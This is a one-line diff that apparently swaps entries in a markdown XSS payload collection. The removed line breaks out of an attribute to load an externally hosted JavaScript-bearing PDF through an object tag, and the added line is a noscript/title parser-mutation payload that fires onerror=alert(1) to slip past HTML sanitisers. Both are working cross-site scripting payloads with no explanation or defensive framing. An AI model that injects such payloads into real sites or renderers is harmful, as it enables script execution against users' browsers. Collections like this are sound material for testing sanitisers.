@@ -1,1 +1,1 @@
-[XSS]("><object data="http://corkami.googlecode.com/svn/!svn/bc/480/trunk/misc/pdf/helloworld_js_X.pdf">)
+[XSS]("><noscript><p title="</noscript><img src=x onerror=alert(1)>">)
